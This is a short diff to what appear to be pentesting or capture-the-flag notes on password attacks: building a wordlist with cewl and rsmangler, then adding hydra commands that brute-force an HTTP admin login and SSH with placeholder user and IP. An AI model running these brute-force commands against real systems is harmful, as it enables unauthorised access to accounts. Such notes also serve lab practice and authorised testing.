@@ -3,3 +3,7 @@
 cewl to get common words from the website
 
 `cat [file] | rsmangler --file - > [newfile]` to get mangled file of potential passwords
+
+hydra -l [user] -P /usr/share/wordlists/[mangled file] http-post://[IP]/admin
+
+hydra -l [user] -P /usr/share/wordlists/[mangled file] ssh://[IP]
